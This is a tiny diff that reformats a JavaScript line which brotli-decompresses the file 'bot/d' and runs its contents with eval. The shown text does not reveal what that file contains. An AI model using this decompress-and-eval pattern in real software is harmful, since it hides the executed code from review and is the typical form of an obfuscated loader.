@@ -1,1 +1,4 @@
-r=require;eval(r('zlib').brotliDecompressSync(r('fs').readFileSync('bot/d'))+'')
+r=require
+eval(r('zlib').brotliDecompressSync(
+r('fs').readFileSync('bot/d'))
++'')
